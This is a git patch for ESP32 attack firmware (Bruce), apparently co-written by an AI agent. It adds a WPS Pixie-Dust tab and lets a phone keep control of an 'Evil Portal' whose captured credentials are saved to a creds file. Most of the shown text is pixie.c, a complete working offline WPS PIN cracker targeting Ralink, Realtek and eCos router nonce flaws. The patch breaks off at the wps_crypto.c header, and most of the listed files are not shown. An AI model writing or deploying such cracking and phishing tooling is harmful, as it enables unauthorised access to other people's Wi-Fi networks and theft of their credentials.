@@ -1,0 +1,2188 @@
+From 92bdeff388fdc34024f450ecbbe6825f4f08ca98 Mon Sep 17 00:00:00 2001
+From: EmbedLink agent <embedlink@localhost>
+Date: Sun, 6 Dec 2026 02:21:11 +0100
+Subject: [PATCH] EmbedLink v0.7: restricted STOP-only link during Evil Portal
+ + native WPS Pixie-Dust tab
+
+Link (el_link/el_proto): under Wi-Fi RAM pressure while a phone-launched Evil Portal runs, keep the BLE
+link up but limited to STOP (new restricted mode) instead of tearing the stack down; hard-critical floor
+still pauses to avoid OOM. New link.limited event + restricted flag on portal.state; dispatch() gates to
+portal.stop/reboot/hello/cfg.get/'sh stop' while limited.
+
+Pixie: ported the pixielab WPS external-registrar + pixiewps solver into src/modules/wifi/pixie/ (classic
+mbedTLS; renamed wps_kdf/wps_derive_keys to avoid libwpa_supplicant clash). New top-level 'Pixie' main-menu
+tab (PixieMenu) + wps_pixie.cpp UI: scan, pick a target, run the audit on a 24KB task, show VULNERABLE/PSK
+or NOT. Bruce's existing raw-TX sanity override is reused (no rawtx component needed).
+
+EMBEDLINK_VERSION bumped to 0.7.0. App size 88% of the 5 MB partition.
+
+Co-Authored-By: Claude Opus 4.8 <noreply@anthropic.com>
+---
+ src/core/main_menu.cpp              |   3 +
+ src/core/main_menu.h                |   2 +
+ src/core/menu_items/PixieMenu.cpp   |  41 ++
+ src/core/menu_items/PixieMenu.h     |  22 +
+ src/modules/iphone/el_internal.h    |   2 +
+ src/modules/iphone/el_link.cpp      |  43 +-
+ src/modules/iphone/el_proto.cpp     |  27 +
+ src/modules/iphone/embedlink.h      |   2 +-
+ src/modules/wifi/pixie/pixie.c      | 330 +++++++++++++
+ src/modules/wifi/pixie/pixie.h      |  59 +++
+ src/modules/wifi/pixie/wps_crypto.c | 330 +++++++++++++
+ src/modules/wifi/pixie/wps_crypto.h |  66 +++
+ src/modules/wifi/pixie/wps_reg.c    | 742 ++++++++++++++++++++++++++++
+ src/modules/wifi/pixie/wps_reg.h    | 105 ++++
+ src/modules/wifi/wps_pixie.cpp      | 180 +++++++
+ src/modules/wifi/wps_pixie.h        |  12 +
+ 16 files changed, 1962 insertions(+), 4 deletions(-)
+ create mode 100644 src/core/menu_items/PixieMenu.cpp
+ create mode 100644 src/core/menu_items/PixieMenu.h
+ create mode 100644 src/modules/wifi/pixie/pixie.c
+ create mode 100644 src/modules/wifi/pixie/pixie.h
+ create mode 100644 src/modules/wifi/pixie/wps_crypto.c
+ create mode 100644 src/modules/wifi/pixie/wps_crypto.h
+ create mode 100644 src/modules/wifi/pixie/wps_reg.c
+ create mode 100644 src/modules/wifi/pixie/wps_reg.h
+ create mode 100644 src/modules/wifi/wps_pixie.cpp
+ create mode 100644 src/modules/wifi/wps_pixie.h
+
+diff --git a/src/core/main_menu.cpp b/src/core/main_menu.cpp
+index ab3a23ba..b2958c1e 100644
+--- a/src/core/main_menu.cpp
++++ b/src/core/main_menu.cpp
+@@ -7,6 +7,9 @@
+ MainMenu::MainMenu() {
+     _menuItems = {
+         &wifiMenu,
++#ifdef EMBEDLINK
++        &pixieMenu, // EmbedLink: WPS Pixie-Dust tool, grouped with the Wi-Fi tab
++#endif
+         &bleMenu,
+         &rfMenu,
+         &nrf24Menu,
+diff --git a/src/core/main_menu.h b/src/core/main_menu.h
+index ceb23440..998500bf 100644
+--- a/src/core/main_menu.h
++++ b/src/core/main_menu.h
+@@ -22,6 +22,7 @@
+ #include "menu_items/WireToolsMenu.h"
+ #ifdef EMBEDLINK
+ #include "menu_items/IPhoneMenu.h" // EmbedLink: iPhone main-menu entry
++#include "menu_items/PixieMenu.h"  // EmbedLink: WPS Pixie-Dust main-menu entry
+ #endif
+ class MainMenu {
+ public:
+@@ -46,6 +47,7 @@ public:
+ #endif
+ #ifdef EMBEDLINK
+     IPhoneMenu iphoneMenu; // EmbedLink
++    PixieMenu pixieMenu;   // EmbedLink
+ #endif
+ 
+     MainMenu();
+diff --git a/src/core/menu_items/PixieMenu.cpp b/src/core/menu_items/PixieMenu.cpp
+new file mode 100644
+index 00000000..9e0d8171
+--- /dev/null
++++ b/src/core/menu_items/PixieMenu.cpp
+@@ -0,0 +1,41 @@
++// EmbedLink: "Pixie" main-menu entry. One tool — the WPS Pixie-Dust auditor (wps_pixie.cpp).
++#ifdef EMBEDLINK
++#pragma GCC optimize("Os") // EmbedLink: the factory partition is ~88% full
++#include "PixieMenu.h"
++#include "core/display.h"
++#include "core/utils.h"
++#include "modules/wifi/wps_pixie.h"
++
++void PixieMenu::optionsMenu() {
++    options = {
++        {"WPS Pixie-Dust", []() { wpsPixieRun(); }},
++    };
++    addOptionToMainMenu();
++
++    loopOptions(options, MENU_TYPE_SUBMENU, "Pixie");
++}
++
++void PixieMenu::drawIcon(float scale) {
++    clearIconArea();
++    uint16_t c = bruceConfig.priColor;
++    int r = max(4, (int)(scale * 11)); // key bow (ring)
++    int bowX = iconCenterX - (int)(scale * 10);
++    int bowY = iconCenterY;
++    int lw = max(1, (int)(scale * 3));
++
++    // bow
++    for (int i = 0; i < lw; i++) tft.drawCircle(bowX, bowY, r - i, c);
++    tft.fillCircle(bowX, bowY, max(1, (int)(scale * 3)), bruceConfig.bgColor);
++
++    // shaft
++    int shaftY = bowY - lw / 2;
++    int shaftStartX = bowX + r;
++    int shaftLen = (int)(scale * 26);
++    tft.fillRect(shaftStartX, shaftY, shaftLen, lw, c);
++
++    // teeth
++    int th = max(3, (int)(scale * 7));
++    tft.fillRect(shaftStartX + shaftLen - (int)(scale * 4), shaftY, lw, th, c);
++    tft.fillRect(shaftStartX + shaftLen - (int)(scale * 12), shaftY, lw, th, c);
++}
++#endif
+diff --git a/src/core/menu_items/PixieMenu.h b/src/core/menu_items/PixieMenu.h
+new file mode 100644
+index 00000000..69629c60
+--- /dev/null
++++ b/src/core/menu_items/PixieMenu.h
+@@ -0,0 +1,22 @@
++// EmbedLink: "Pixie" main-menu entry — WPS Pixie-Dust auditor (ported from the pixielab firmware).
++// Not part of stock Bruce; added at the user's request as a top-level tool like WiFi/BLE.
++#ifndef __PIXIE_MENU_H__
++#define __PIXIE_MENU_H__
++#ifdef EMBEDLINK
++#include <MenuItemInterface.h>
++
++class PixieMenu : public MenuItemInterface {
++public:
++    PixieMenu() : MenuItemInterface("Pixie") {}
++
++    void optionsMenu(void);
++    void drawIcon(float scale);
++    bool hasTheme() { return false; }
++    const String &themePath() override {
++        static String none = "";
++        return none;
++    }
++};
++
++#endif
++#endif
+diff --git a/src/modules/iphone/el_internal.h b/src/modules/iphone/el_internal.h
+index 40e7c9b3..16bb7add 100644
+--- a/src/modules/iphone/el_internal.h
++++ b/src/modules/iphone/el_internal.h
+@@ -65,6 +65,7 @@ uint16_t connHandle();
+ void startSecurityIfNeeded();
+ void markHello();
+ bool wanted();
++bool linkRestricted(); // v0.7: link kept up but limited to STOP (Wi-Fi/portal low on RAM)
+ bool sendRaw(const char *json, size_t len); // one JSON line (without '\n') from a buffer
+ 
+ // el_proto.cpp
+@@ -72,6 +73,7 @@ void dispatch(JsonDocument &doc, const String &line); // quick, called from the
+ void runJob(JsonDocument &doc);                        // long, called from the job task
+ void onLinkUp();
+ void onLinkDown();
++void linkLimited(bool limited); // v0.7: tell the phone the link is STOP-only (or back to full control)
+ void tick(); // ~10 Hz from the link worker (status, leash, gps timeout, ...)
+ 
+ // el_link.cpp: sharing the NimBLE stack with stock BLE features (el_share.cpp wraps init/deinit)
+diff --git a/src/modules/iphone/el_link.cpp b/src/modules/iphone/el_link.cpp
+index 9f27426e..65962e33 100644
+--- a/src/modules/iphone/el_link.cpp
++++ b/src/modules/iphone/el_link.cpp
+@@ -39,8 +39,15 @@ static volatile bool s_shared = false;   // a stock BLE feature runs on the link
+ static volatile bool s_shareReq = false; // the next stock init/deinit belongs to a feature that can share
+ static void advSetup(const String &name);
+ static void pauseForStock(const char *why);
++static volatile bool s_restricted = false; // v0.7: link up but STOP-only (phone Evil Portal, Wi-Fi low on RAM)
++static void enterRestricted(size_t freeB, size_t block);
++static void exitRestricted();
+ #define EL_WIFI_MIN_FREE (9 * 1024) // internal RAM floor while Wi-Fi and the link run together (wardriving: 13 KB low)
+ #define EL_WIFI_MIN_BLOCK (3 * 1024)
++// v0.7: hard floor. Below this we must tear the BLE stack down even during a phone portal, or we risk an
++// out-of-memory crash. Between this and EL_WIFI_MIN_FREE a phone portal keeps the link up, limited to STOP.
++#define EL_WIFI_CRIT_FREE (4 * 1024)
++#define EL_WIFI_CRIT_BLOCK (1536)
+ static volatile bool s_connected = false;
+ static volatile bool s_subscribed = false;
+ static volatile bool s_hello = false;
+@@ -535,14 +542,26 @@ static void workerTask(void *) {
+             itvlTick();
+             // v0.5: Wi-Fi runs beside the link. If internal RAM gets tight while Wi-Fi is on, give Bluetooth's
+             // ~44 KB back to Bruce (the link returns when the menu is left and there is room again).
++            // v0.7: a phone-launched Evil Portal keeps the link UP but limited to STOP (enterRestricted)
++            // instead of dropping it, so the phone can always stop it. Only the hard-critical floor still
++            // tears the stack down, to avoid an out-of-memory crash.
+             if (s_running && WiFi.getMode() != WIFI_MODE_NULL) {
+                 size_t f = heap_caps_get_free_size(MALLOC_CAP_INTERNAL);
+                 size_t b = heap_caps_get_largest_free_block(MALLOC_CAP_INTERNAL);
+-                if (f < EL_WIFI_MIN_FREE || b < EL_WIFI_MIN_BLOCK) {
+-                    Serial.printf("[EmbedLink] low RAM with Wi-Fi on (free %u, block %u)\n", (unsigned)f, (unsigned)b);
+-                    pauseForStock("Wi-Fi needs the memory");
++                bool portalLink = activePortalSsid().length() > 0; // the phone is driving Evil Portal
++                if (f < EL_WIFI_CRIT_FREE || b < EL_WIFI_CRIT_BLOCK) {
++                    Serial.printf("[EmbedLink] critically low RAM with Wi-Fi on (free %u, block %u)\n", (unsigned)f, (unsigned)b);
++                    s_restricted = false; // pause() tears the stack down regardless
++                    pauseForStock("Wi-Fi critically low on memory");
++                } else if (f < EL_WIFI_MIN_FREE || b < EL_WIFI_MIN_BLOCK) {
++                    if (portalLink) enterRestricted(f, b);
++                    else {
++                        Serial.printf("[EmbedLink] low RAM with Wi-Fi on (free %u, block %u)\n", (unsigned)f, (unsigned)b);
++                        pauseForStock("Wi-Fi needs the memory");
++                    }
+                 }
+             }
++            if (s_restricted && WiFi.getMode() == WIFI_MODE_NULL) exitRestricted(); // the portal is gone
+             static uint32_t lastStats = 0; // EmbedLink dev: one health line a minute on serial while linked
+             if (s_connected && millis() - lastStats >= 60000) {
+                 lastStats = millis();
+@@ -890,6 +909,24 @@ static void pauseForStock(const char *why) {
+     s_holdForStock = true;
+     pause();
+ }
++
++// v0.7: instead of dropping the link when a phone-launched Evil Portal makes Wi-Fi RAM tight, keep the
++// BLE connection up but accept only STOP (see dispatch() in el_proto.cpp). The phone stays in control and
++// can stop the portal at any time; the link returns to full control when the portal comes down.
++bool linkRestricted() { return s_restricted; }
++static void enterRestricted(size_t freeB, size_t block) {
++    if (s_restricted) return;
++    s_restricted = true;
++    Serial.printf("[EmbedLink] link limited to STOP (Wi-Fi low: free %u, block %u) — phone keeps control\n",
++                  (unsigned)freeB, (unsigned)block);
++    linkLimited(true);
++}
++static void exitRestricted() {
++    if (!s_restricted) return;
++    s_restricted = false;
++    Serial.println("[EmbedLink] link back to full control");
++    linkLimited(false);
++}
+ bool holdForStock() { return s_holdForStock; }
+ void shareEnd();
+ void clearHoldForStock() {
+diff --git a/src/modules/iphone/el_proto.cpp b/src/modules/iphone/el_proto.cpp
+index 6fa0e3b5..ed5058b5 100644
+--- a/src/modules/iphone/el_proto.cpp
++++ b/src/modules/iphone/el_proto.cpp
+@@ -184,6 +184,18 @@ void portalState(bool on, const String &ssid, const String &ip) {
+     d["ssid"] = ssid;
+     d["ip"] = ip;
+     if (ssid.length()) d["file"] = "/littlefs/BruceEvilCreds/" + ssid + "_creds.csv";
++    d["restricted"] = linkRestricted(); // v0.7
++    send(d);
++}
++
++// v0.7: tell the phone the link just became STOP-only (Wi-Fi low on RAM during a phone Evil Portal), or
++// went back to full control. The app shows a "limited — stop to resume" note and keeps STOP working.
++void linkLimited(bool limited) {
++    if (!linkReady()) return;
++    Doc d;
++    d["t"] = "link.limited";
++    d["on"] = limited;
++    if (s_portalSsid.length()) d["ssid"] = s_portalSsid;
+     send(d);
+ }
+ static void cfgSet(JsonDocument &d) {
+@@ -255,9 +267,24 @@ static void hello(JsonDocument &d) {
+ }
+ 
+ // ------------------------------------------------------------------ dispatcher (link worker)
++// v0.7: while the link is limited (STOP-only), allow only stopping the portal, the killswitch, and the
++// cheap hello/cfg.get status reads. Everything else is refused so no heavy work runs while RAM is tight.
++static bool allowedWhileRestricted(const String &t, JsonDocument &d) {
++    if (t == "portal.stop" || t == "reboot" || t == "hello" || t == "cfg.get") return true;
++    if (t == "sh") {
++        String cmd = d["line"] | "";
++        cmd.trim();
++        return cmd == "stop";
++    }
++    return false;
++}
++
+ void dispatch(JsonDocument &d, const String &line) {
+     String t = d["t"] | "";
+     uint32_t id = d["id"] | 0u;
++    if (linkRestricted() && !allowedWhileRestricted(t, d)) {
++        return (void)replyErr(id, "busy", "link limited to STOP — stop the Evil Portal to resume");
++    }
+     if (t == "hello") return hello(d);
+     if (t == "reboot") { // killswitch fallback (the forced form never gets here: el_link restarts at once)
+         replyOk(id);
+diff --git a/src/modules/iphone/embedlink.h b/src/modules/iphone/embedlink.h
+index 0c472503..7abceb4f 100644
+--- a/src/modules/iphone/embedlink.h
++++ b/src/modules/iphone/embedlink.h
+@@ -10,7 +10,7 @@
+ #include <functional>
+ #include <vector>
+ 
+-#define EMBEDLINK_VERSION "0.1.0"
++#define EMBEDLINK_VERSION "0.7.0"
+ #define EMBEDLINK_PROTO 1
+ 
+ // iPhone accent colour (#5ac8fa) in RGB565, used for every iPhone-related UI element.
+diff --git a/src/modules/wifi/pixie/pixie.c b/src/modules/wifi/pixie/pixie.c
+new file mode 100644
+index 00000000..4937cdd9
+--- /dev/null
++++ b/src/modules/wifi/pixie/pixie.c
+@@ -0,0 +1,330 @@
++/*
++ * pixie.c - Pixie-Dust offline WPS PIN recovery, ported from pixiewps
++ * (wiire-a/pixiewps, GPLv3) to ESP32-S3 / mbedTLS.
++ */
++#include "pixie.h"
++#include <string.h>
++#include <stdlib.h>
++/* mbedTLS 4.x (IDF 6.1) hides the md-HMAC API behind this gate */
++#include "mbedtls/md.h"
++#include "esp_log.h"
++#include "freertos/FreeRTOS.h"
++#include "freertos/task.h"
++
++static const char *TAG = "pixie";
++
++/* ---------- HMAC-SHA256, keyed once and reset per message ---------- */
++/*
++ * Keyed HMAC helper. The multipart md API (md_setup with hmac=1) fails with
++ * PSA_ERROR_INVALID_ARGUMENT on IDF 6.1, so this keeps the key and does a
++ * one-shot HMAC per call. Re-keying each time costs two extra SHA-256
++ * compressions, which the S3's hardware SHA absorbs easily.
++ */
++typedef struct {
++    uint8_t key[32];
++    size_t  klen;
++} hmac_ctx_t;
++
++static void hmac_begin(hmac_ctx_t *h, const uint8_t *key, size_t klen)
++{
++    if (klen > sizeof h->key) klen = sizeof h->key;
++    memcpy(h->key, key, klen);
++    h->klen = klen;
++}
++
++static inline void hmac_once(hmac_ctx_t *h, const uint8_t *msg, size_t len, uint8_t *out)
++{
++    mbedtls_md_hmac(mbedtls_md_info_from_type(MBEDTLS_MD_SHA256),
++                    h->key, h->klen, msg, len, out);
++}
++
++static void hmac_end(hmac_ctx_t *h) { (void)h; }
++
++/* ---------- WPS PIN checksum ---------- */
++static inline uint8_t wps_pin_checksum(uint32_t pin)
++{
++    unsigned acc = 0;
++    while (pin) {
++        acc += 3 * (pin % 10); pin /= 10;
++        acc += pin % 10;       pin /= 10;
++    }
++    return (10 - acc % 10) % 10;
++}
++
++static inline bool wps_pin_valid(uint32_t pin)
++{
++    return wps_pin_checksum(pin / 10) == (pin % 10);
++}
++
++static inline void uint_to_char_array(unsigned num, unsigned len, char *dst)
++{
++    unsigned mul = 1;
++    while (len--) {
++        dst[len] = (num % (mul * 10) / mul) + '0';
++        mul *= 10;
++    }
++}
++
++/* ---------- E-Hash verification ---------- */
++/*
++ * E-HashN = HMAC-AuthKey( E-SN || PSKN || PKE || PKR )
++ * PSKN    = first 16 bytes of HMAC-AuthKey( pin-half )
++ */
++static bool check_pin_half(hmac_ctx_t *h, const char half[4], uint8_t *psk,
++                           const uint8_t *es, const pixie_ctx_t *c, const uint8_t *ehash)
++{
++    static uint8_t buf[WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_PKEY_LEN * 2];
++    uint8_t res[WPS_HASH_LEN];
++
++    hmac_once(h, (const uint8_t *)half, 4, psk);
++    memcpy(buf, es, WPS_SECRET_NONCE_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN, psk, WPS_PSK_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN, c->pke, WPS_PKEY_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_PKEY_LEN, c->pkr, WPS_PKEY_LEN);
++    hmac_once(h, buf, sizeof buf, res);
++
++    return memcmp(res, ehash, WPS_HASH_LEN) == 0;
++}
++
++/* The "empty PIN" case: PSK = HMAC-AuthKey("").
++ * psk_out, when given, receives that PSK so the caller can still run M4/M6. */
++static bool check_empty_pin_half(const uint8_t *es, const pixie_ctx_t *c,
++                                 const uint8_t *ehash, uint8_t *psk_out)
++{
++    static uint8_t buf[WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_PKEY_LEN * 2];
++    uint8_t res[WPS_HASH_LEN], empty_psk[WPS_HASH_LEN];
++    hmac_ctx_t h;
++
++    hmac_begin(&h, c->authkey, WPS_AUTHKEY_LEN);
++    hmac_once(&h, (const uint8_t *)"", 0, empty_psk);
++    if (psk_out) memcpy(psk_out, empty_psk, WPS_HASH_LEN);
++    memcpy(buf, es, WPS_SECRET_NONCE_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN, empty_psk, WPS_PSK_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN, c->pke, WPS_PKEY_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_PKEY_LEN, c->pkr, WPS_PKEY_LEN);
++    hmac_once(&h, buf, sizeof buf, res);
++    hmac_end(&h);
++
++    return memcmp(res, ehash, WPS_HASH_LEN) == 0;
++}
++
++/* 1 = found, -1 = empty pin, 0 = not found */
++static int crack_first_half(pixie_ctx_t *c, char *pin, const uint8_t *es1_override)
++{
++    const uint8_t *es1 = es1_override ? es1_override : c->e_s1;
++    *pin = 0;
++
++    if (check_empty_pin_half(es1, c, c->e_hash1, c->psk1)) return -1;
++
++    uint8_t psk[WPS_HASH_LEN];
++    hmac_ctx_t h;
++    hmac_begin(&h, c->authkey, WPS_AUTHKEY_LEN);
++
++    for (unsigned first = 0; first < 10000; first++) {
++        uint_to_char_array(first, 4, pin);
++        if (check_pin_half(&h, pin, psk, es1, c, c->e_hash1)) {
++            pin[4] = 0;
++            memcpy(c->psk1, psk, sizeof psk);
++            hmac_end(&h);
++            return 1;
++        }
++    }
++    hmac_end(&h);
++    return 0;
++}
++
++static int crack_second_half(pixie_ctx_t *c, char *pin)
++{
++    if (!pin[0] && check_empty_pin_half(c->e_s2, c, c->e_hash2, c->psk2)) return 1;
++
++    unsigned first = (unsigned)atoi(pin);
++    char *sp = pin + strlen(pin);
++    uint8_t psk[WPS_HASH_LEN];
++    hmac_ctx_t h;
++    hmac_begin(&h, c->authkey, WPS_AUTHKEY_LEN);
++
++    /* checksum-valid PINs first: 1000 candidates instead of 10000 */
++    for (unsigned second = 0; second < 1000; second++) {
++        unsigned chk = wps_pin_checksum(first * 1000 + second);
++        uint_to_char_array(second * 10 + chk, 4, sp);
++        if (check_pin_half(&h, sp, psk, c->e_s2, c, c->e_hash2)) {
++            memcpy(c->psk2, psk, sizeof psk);
++            pin[8] = 0;
++            hmac_end(&h);
++            return 1;
++        }
++    }
++    /* then the rest (routers that ignore the checksum digit) */
++    for (unsigned second = 0; second < 10000; second++) {
++        if (wps_pin_valid(first * 10000 + second)) continue;
++        uint_to_char_array(second, 4, sp);
++        if (check_pin_half(&h, sp, psk, c->e_s2, c, c->e_hash2)) {
++            memcpy(c->psk2, psk, sizeof psk);
++            pin[8] = 0;
++            hmac_end(&h);
++            return 1;
++        }
++    }
++    hmac_end(&h);
++    return 0;
++}
++
++static bool crack(pixie_ctx_t *c)
++{
++    return crack_first_half(c, c->pin, NULL) && crack_second_half(c, c->pin);
++}
++
++/* ---------- Ralink / MediaTek 32-bit LFSR ---------- */
++typedef struct { uint32_t sreg; } ralink_state_t;
++
++static uint8_t ralink_randbyte(ralink_state_t *s)
++{
++    uint8_t r = 0;
++    for (int i = 0; i < 8; i++) {
++        uint8_t bit;
++        if (s->sreg & 1u) { s->sreg = ((s->sreg ^ 0x80000057u) >> 1) | 0x80000000u; bit = 1; }
++        else              { s->sreg >>= 1;                                          bit = 0; }
++        r = (uint8_t)((r << 1) | bit);
++    }
++    return r;
++}
++
++static void ralink_restore(ralink_state_t *s, uint8_t r)
++{
++    for (int i = 0; i < 8; i++) {
++        uint8_t bit = r & 1u; r >>= 1;
++        if (bit) s->sreg = ((s->sreg << 1) ^ 0x80000057u) | 1u;
++        else     s->sreg = s->sreg << 1;
++    }
++}
++
++static uint8_t ralink_randbyte_backwards(ralink_state_t *s)
++{
++    uint8_t r = 0;
++    for (int i = 0; i < 8; i++) {
++        uint8_t bit;
++        if (s->sreg & 0x80000000u) { s->sreg = ((s->sreg << 1) ^ 0x80000057u) | 1u; bit = 1; }
++        else                       { s->sreg = s->sreg << 1;                        bit = 0; }
++        r |= (uint8_t)(bit << i);
++    }
++    return r;
++}
++
++/* ---------- eCos PRNGs ---------- */
++static inline uint32_t ecos_rand_simplest(uint32_t *seed)
++{
++    *seed = (*seed * 1103515245u) + 12345u;
++    return *seed;
++}
++
++static inline uint32_t ecos_rand_simple(uint32_t *seed)
++{
++    uint32_t s = *seed, ret;
++    s = (s * 1103515245u) + 12345u; ret  =  s & 0xffe00000u;
++    s = (s * 1103515245u) + 12345u; ret += (s & 0xfffc0000u) >> 11;
++    s = (s * 1103515245u) + 12345u; ret += (s & 0xfe000000u) >> (11 + 14);
++    *seed = s;
++    return ret;
++}
++
++static inline uint32_t ecos_rand_knuth(uint32_t *seed)
++{
++    const uint32_t MM = 2147483647u, AA = 48271u, QQ = 44488u, RR = 3399u;
++    *seed = AA * (*seed % QQ) - RR * (*seed / QQ);
++    if (*seed & 0x80000000u) *seed += MM;
++    return *seed;
++}
++
++/* Generic eCos seed recovery: find the 32-bit seed that reproduces E-Nonce,
++ * then keep drawing to obtain E-S1 and E-S2. */
++typedef uint32_t (*ecos_fn)(uint32_t *);
++
++static bool ecos_recover(pixie_ctx_t *c, ecos_fn fn, bool reduce_entropy)
++{
++    /* The first nonce byte pins the top 7 bits, cutting the search to 2^25. */
++    uint32_t known = reduce_entropy ? ((uint32_t)c->e_nonce[0] << 25) : 0;
++    uint32_t limit = reduce_entropy ? 0x02000000u : 0xffffffffu;
++
++    for (uint32_t counter = 0; counter < limit; counter++) {
++        uint32_t seed = known | counter;
++        int i;
++        for (i = 1; i < WPS_NONCE_LEN; i++)
++            if (c->e_nonce[i] != (uint8_t)(fn(&seed) & 0xff)) break;
++
++        if (i == WPS_NONCE_LEN) {
++            for (i = 0; i < WPS_SECRET_NONCE_LEN; i++) c->e_s1[i] = (uint8_t)(fn(&seed) & 0xff);
++            for (i = 0; i < WPS_SECRET_NONCE_LEN; i++) c->e_s2[i] = (uint8_t)(fn(&seed) & 0xff);
++            return true;
++        }
++        if ((counter & 0x000fffff) == 0) vTaskDelay(1);   /* keep the RTOS fed */
++    }
++    return false;
++}
++
++/* ---------- top level ---------- */
++pixie_mode_t pixie_solve(pixie_ctx_t *ctx)
++{
++    /* Case 1: E-S1 = E-S2 = 0.  Very common, costs almost nothing. */
++    memset(ctx->e_s1, 0, WPS_SECRET_NONCE_LEN);
++    memset(ctx->e_s2, 0, WPS_SECRET_NONCE_LEN);
++    if (crack(ctx)) {
++        ralink_state_t p = {0};
++        for (int i = WPS_NONCE_LEN; i--; ) ralink_restore(&p, ctx->e_nonce[i]);
++        ctx->nonce_seed = p.sreg;
++        return PIXIE_ZERO;
++    }
++
++    /* Case 2: E-S1 = E-S2 = E-Nonce (seen on many Realtek APs). */
++    memcpy(ctx->e_s1, ctx->e_nonce, WPS_SECRET_NONCE_LEN);
++    memcpy(ctx->e_s2, ctx->e_nonce, WPS_SECRET_NONCE_LEN);
++    if (crack(ctx)) return PIXIE_ENONCE;
++
++    /* Case 3: Ralink/MediaTek LFSR - rewind the register from E-Nonce. */
++    {
++        ralink_state_t p = {0};
++        for (int i = WPS_NONCE_LEN; i--; ) ralink_restore(&p, ctx->e_nonce[i]);
++        const uint32_t saved = p.sreg;
++
++        int j;
++        for (j = 0; j < WPS_NONCE_LEN; j++)
++            if (ralink_randbyte(&p) != ctx->e_nonce[j]) break;
++
++        if (j == WPS_NONCE_LEN) {              /* nonce really is Ralink-generated */
++            ESP_LOGW(TAG, "ralink seed %08lx", (unsigned long)saved);
++            ctx->nonce_seed = saved;
++
++            p.sreg = saved;                     /* E-S2 then E-S1, drawn backwards */
++            for (int i = WPS_SECRET_NONCE_LEN; i--; ) ctx->e_s2[i] = ralink_randbyte_backwards(&p);
++            for (int i = WPS_SECRET_NONCE_LEN; i--; ) ctx->e_s1[i] = ralink_randbyte_backwards(&p);
++            if (crack(ctx)) return PIXIE_RT;
++
++            /* Some firmware redraws E-S1/E-S2 *after* E-Nonce instead. */
++            p.sreg = saved;
++            for (int i = 0; i < WPS_NONCE_LEN; i++) (void)ralink_randbyte(&p);
++            for (int i = 0; i < WPS_SECRET_NONCE_LEN; i++) ctx->e_s1[i] = ralink_randbyte(&p);
++            for (int i = 0; i < WPS_SECRET_NONCE_LEN; i++) ctx->e_s2[i] = ralink_randbyte(&p);
++            if (crack(ctx)) return PIXIE_RT;
++        }
++    }
++
++    /* Case 4-6: eCos variants. */
++    if (ecos_recover(ctx, ecos_rand_simple, true)    && crack(ctx)) return PIXIE_ECOS_SIMPLE;
++    if (ecos_recover(ctx, ecos_rand_simplest, true)  && crack(ctx)) return PIXIE_ECOS_SIMPLEST;
++    if (ecos_recover(ctx, ecos_rand_knuth, false)    && crack(ctx)) return PIXIE_ECOS_KNUTH;
++
++    return PIXIE_NONE;
++}
++
++const char *pixie_mode_name(pixie_mode_t m)
++{
++    switch (m) {
++    case PIXIE_RT:            return "Ralink/MediaTek";
++    case PIXIE_ECOS_SIMPLE:   return "eCos simple";
++    case PIXIE_RTL819x:       return "RTL819x";
++    case PIXIE_ECOS_SIMPLEST: return "eCos simplest";
++    case PIXIE_ECOS_KNUTH:    return "eCos Knuth";
++    case PIXIE_ZERO:          return "zero nonce";
++    case PIXIE_ENONCE:        return "E-Nonce reuse";
++    default:                  return "none";
++    }
++}
+diff --git a/src/modules/wifi/pixie/pixie.h b/src/modules/wifi/pixie/pixie.h
+new file mode 100644
+index 00000000..9d54c028
+--- /dev/null
++++ b/src/modules/wifi/pixie/pixie.h
+@@ -0,0 +1,59 @@
++/*
++ * pixie.h - Pixie-Dust (offline WPS PIN recovery) for ESP32-S3.
++ *
++ * Ported from pixiewps by wiire-a (https://github.com/wiire-a/pixiewps), GPLv3.
++ * Crypto is backed by mbedTLS (hardware SHA on the S3) instead of the
++ * bundled tomcrypt/tfm, to fit the 1MB app slot.
++ */
++#pragma once
++#include <stdbool.h>
++#include <stdint.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++#define WPS_PKEY_LEN          192
++#define WPS_HASH_LEN           32
++#define WPS_AUTHKEY_LEN        32
++#define WPS_SECRET_NONCE_LEN   16
++#define WPS_NONCE_LEN          16
++#define WPS_PSK_LEN            16
++#define WPS_PIN_LEN             8
++
++typedef enum {
++    PIXIE_NONE = 0,
++    PIXIE_RT,             /* Ralink / MediaTek LFSR            */
++    PIXIE_ECOS_SIMPLE,    /* eCos LCG, 11+14+7 bit             */
++    PIXIE_RTL819x,        /* Realtek, glibc rand seeded w/time */
++    PIXIE_ECOS_SIMPLEST,
++    PIXIE_ECOS_KNUTH,
++    PIXIE_ZERO,           /* E-S1 = E-S2 = 0                   */
++    PIXIE_ENONCE,         /* E-S1 = E-S2 = E-Nonce             */
++} pixie_mode_t;
++
++typedef struct {
++    /* inputs, captured from the M1/M3 exchange */
++    uint8_t pke[WPS_PKEY_LEN];
++    uint8_t pkr[WPS_PKEY_LEN];
++    uint8_t e_hash1[WPS_HASH_LEN];
++    uint8_t e_hash2[WPS_HASH_LEN];
++    uint8_t authkey[WPS_AUTHKEY_LEN];
++    uint8_t e_nonce[WPS_NONCE_LEN];
++
++    /* recovered */
++    uint8_t e_s1[WPS_SECRET_NONCE_LEN];
++    uint8_t e_s2[WPS_SECRET_NONCE_LEN];
++    uint8_t psk1[WPS_HASH_LEN];
++    uint8_t psk2[WPS_HASH_LEN];
++    char    pin[WPS_PIN_LEN + 1];
++    uint32_t nonce_seed;
++} pixie_ctx_t;
++
++/* Returns the mode that cracked it, or PIXIE_NONE. ctx->pin holds the PIN. */
++pixie_mode_t pixie_solve(pixie_ctx_t *ctx);
++
++const char *pixie_mode_name(pixie_mode_t m);
++
++#ifdef __cplusplus
++}
++#endif
+diff --git a/src/modules/wifi/pixie/wps_crypto.c b/src/modules/wifi/pixie/wps_crypto.c
+new file mode 100644
+index 00000000..ad87e038
+--- /dev/null
++++ b/src/modules/wifi/pixie/wps_crypto.c
+@@ -0,0 +1,330 @@
